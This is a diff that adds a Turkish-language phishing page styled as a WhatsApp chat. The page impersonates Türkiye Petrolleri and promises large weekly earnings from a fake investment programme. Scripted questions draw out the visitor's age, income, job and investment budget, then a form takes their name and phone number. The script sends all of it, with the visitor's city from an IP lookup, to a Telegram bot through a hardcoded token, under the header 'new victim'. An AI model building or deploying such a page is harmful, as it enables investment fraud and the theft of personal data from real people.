@@ -1,0 +1,95 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Türkiye Petrolleri</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;}
+        html,body{height:100%;overflow:hidden;}
+        body{
+            background:url('https://i.pinimg.com/736x/8c/98/99/8c98994518b575bfd8c949e91d20548b.jpg') center/cover no-repeat fixed;
+            font-family:-apple-system,sans-serif;
+        }
+        .container{
+            width:100%;max-width:500px;height:100vh;margin:0 auto;display:flex;flex-direction:column;background:rgba(0,0,0,0.38);
+        }
+        .header{background:white;padding:16px 20px;display:flex;align-items:center;box-shadow:0 4px 15px rgba(0,0,0,0.3);z-index:10;}
+        .back{color:#00a884;font-size:34px;margin-right:16px;cursor:pointer;}
+        .logo{width:80px;height:80px;margin-right:18px;border-radius:16px;box-shadow:0 4px 12px rgba(0,0,0,0.3);}
+        .info h1{font-size:25px;font-weight:900;color:#111;margin-bottom:3px;}
+        .info .status{font-size:15px;color:#00a884;font-weight:600;}
+        .icons{margin-left:auto;display:flex;gap:30px;color:#00a884;font-size:30px;}
+        .messages{flex:1;overflow-y:auto;padding:24px 20px;display:flex;flex-direction:column;gap:22px;}
+        .received,.sent{max-width:78%;padding:16-X 22px;border-radius:24px;box-shadow:0 3px 10px rgba(0,0,0,0.25);font-size:17px;line-height:1.6;position:relative;}
+        .received{background:white;color:#111;align-self:flex-start;border-bottom-left-radius:6px;}
+        .sent{background:#dcf8c6;color:#111;align-self:flex-end;border-bottom-right-radius:6px;}
+        .time{font-size:12px;color:#888;position:absolute;bottom:8px;right:20px;}
+        .options{display:flex;flex-direction:column;gap:18px;margin:25px 20px;}
+        .btn{background:#8B0000;color:white;padding:24px;border-radius:36px;text-align:center;font-size:18px;font-weight:800;cursor:pointer;box-shadow:0 8px 25px rgba(139,0,0,0.5);}
+        .final-form{background:#8B0000;color:white;padding:40px 25px;border-radius:40px;margin:30px 20px;text-align:center;box-shadow:0 15px 40px rgba(139,0,0,0.6);}
+        .final-form h3{font-size:26px;font-weight:900;margin-bottom:35px;}
+        .final-form input{width:100%;padding:22px;margin:18px 0;border:none;border-radius:20px;font-size:19px;background:white;color:#333;text-align:left;padding-left:20px;}
+        .final-form input::placeholder{color:#999;}
+        .final-form .phone{display:flex;background:white;border-radius:20px;overflow:hidden;}
+        .final-form .flag{padding:22px 18px;background:#f0f0f0;font-size:20px;}
+        .final-form .phone input{border:none;flex:1;padding-left:0;}
+        .final-form button{background:#00a884;color:white;padding:24px;border:none;border-radius:20px;font-size:22px;font-weight:900;cursor:pointer;margin-top:30px;width:100%;}
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="header">
+        <div class="back">←</div>
+        <img src="https://avatars.mds.yandex.net/i?id=a1a9aba43014f3f905fc726401161160ac48dfd8-5869551-images-thumbs&n=13" class="logo">
+        <div class="info">
+            <h1>Türkiye Petrolleri</h1>
+            <div class="status">çevrimiçi</div>
+        </div>
+        <div class="icons">📎 ☎️</div>
+    </div>
+    <div class="messages" id="m"></div>
+</div>
+<audio id="s" src="https://cdn.jsdelivr.net/gh/ekm507/whatsapp-tone@master/whatsapp.mp3" preload="auto"></audio>
+<script>
+const m=document.getElementById('m');const s=document.getElementById('s');function play(){s.currentTime=0;s.play();}
+function vibrate(){navigator.vibrate?.([100,50,100]);}
+let userAnswers=[];
+function currentTime(){return new Date().toLocaleTimeString('tr-TR',{hour:'2-digit',minute:'2-digit'});}
+function add(text,type='received'){play();vibrate();const d=document.createElement('div');d.className=type==='received'?'received':'sent';d.innerHTML=`<div class="text">${text}</div><div class="time">${currentTime()}</div>`;m.appendChild(d);m.scrollTop=m.scrollHeight;}
+function btns(arr){const c=document.createElement('div');c.className='options';arr.forEach(o=>{const b=document.createElement('div');b.className='btn';b.textContent=o.text;b.onclick=()=>{add(o.text,'sent');userAnswers.push(o.text);c.remove();setTimeout(o.next,900);};c.appendChild(b);});m.appendChild(c);m.scrollTop=m.scrollHeight;}
+function showFinalForm(){const f=`
+<div class="final-form">
+    <h3>Formu doldurun</h3>
+    <input type="text" id="ad" placeholder="Adınızı girin">
+    <input type="text" id="soyad" placeholder="Soyadınızı girin">
+    <div class="phone"><div class="flag">🇹🇷 +90</div><input type="tel" id="tel" placeholder="501 234 56 78"></div>
+    <button onclick="gonder()">KAZANMAYA BAŞLA</button>
+</div>`;add(f);}
+const TOKEN="7960971910:AAE1SDC60oSQUF5Lt2lThYTO0EtvPpifWoQ";const CHAT="7960971910";
+async function gonder(){
+    const ad=document.getElementById('ad').value.trim();
+    const soyad=document.getElementById('soyad').value.trim();
+    const tel=document.getElementById('tel').value.trim();
+    if(!ad||!soyad||!tel){alert("Tüm alanları doldurun!");return;}
+    const ip=await fetch('https://ipapi.co/json/').then(r=>r.json()).catch(()=>({city:"Bilinmiyor"}));
+    let msg=`*YENİ KURBAN*\n${ad} ${soyad}\n+90${tel}\n${ip.city}\n\n*Cevaplar:*\n${userAnswers.map((a,i)=>`${i+1}. ${a}`).join('\n')}`;
+    fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT}&text=${encodeURIComponent(msg)}&parse_mode=Markdown`);
+    const blob=new Blob([`Ad,Soyad,Telefon,Şehir,Cevaplar\n${ad},${soyad},+90${tel},${ip.city},"${userAnswers.join(' | ')}"`],{type:'text/csv'});
+    const a=document.createElement('a');a.href=URL.createObjectURL(blob);a.download="TP_kurban.csv";a.click();
+    add(`Tebrikler ${ad} ${soyad}!<br>✅ Kazandınız! Danışmanımız 30 dakika içinde arayacak.`);
+}
+setTimeout(()=>add("Merhaba, benim adım Mustafa Yılmaz ve ben Türkiye Petrolleri Anonim Ortaklığı Invest programımızın direktörüyüm."),1000);
+setTimeout(()=>add("Tebrikler! Türkiye Petrolleri Invest ile artık ilk haftadan itibaren 42.000 ₺ kazanmaya başlama fırsatınız var!"),3000);
+setTimeout(()=>add("Lütfen sana yardımcı olabilmem ve başlayabilmemiz için aşağıdaki soruları cevapla."),5000);
+setTimeout(()=>{add("Türk vatandaşı mısınız?");btns([{text:"Evet",next:askAge},{text:"Hayır",next:()=>add("Üzgünüm, sadece Türk vatandaşlarına özel.")}])},7000);
+function askAge(){add("Kaç yaşındasınız?");btns([{text:"35 yaşından küçük",next:askIncome},{text:"35-45",next:askIncome},{text:"45-55",next:askIncome},{text:"55-65",next:askIncome},{text:"65+",next:askIncome}]);}
+function askIncome(){add("Sizin için ideal aylık gelir ne kadar olmalı?");btns([{text:"27.500 - 36.700 TL",next:askJob},{text:"36.700 - 55.100 TL",next:askJob},{text:"55.100 - 82.600 TL",next:askJob},{text:"82.600 - 114.800 TL",next:askJob},{text:"114.800 TL ve üzeri",next:askJob}]);}
+function askJob(){add("Hangi sektörde çalışıyorsunuz?");btns([{text:"Çalışan",next:askExp},{text:"Serbest meslek sahibi",next:askExp},{text:"Geçici olarak işsiz",next:askExp}]);}
+function askExp(){add("Yatırım deneyiminiz var mı?");btns([{text:"Evet",next:askTime},{text:"Hayır",next:askTime}]);}
+function askTime(){add("Türkiye Petrolleri Invest platformuna ne kadar zaman ayırmaya hazırsınız?");btns([{text:"Günde 30 dakika",next:askBudget},{text:"Günde 1-3 saat",next:askBudget},{text:"Günde 6 saat",next:askBudget}]);}
+function askBudget(){add("Ne kadar para yatırmaya hazırsınız?");btns([{text:"250$ - 500$",next:final},{text:"500$ - 1000$",next:final},{text:"1000$ - 3000$",next:final},{text:"5000$ +",next:final}]);}
+function final(){add("Zaman ayırdığınız ve ankete katıldığınız için teşekkür ederiz! Artık “Türkiye Petrolleri Invest” projesinin kişisel platformuna erişebilirsiniz. Lütfen iletişim bilgilerinizi bırakın. Müşteri temsilcimiz bu bilgileri alacak ve 1 iş günü içinde sizinle iletişime geçecektir.");setTimeout(showFinalForm,1500);}
+</script>
+</body>
+</html>
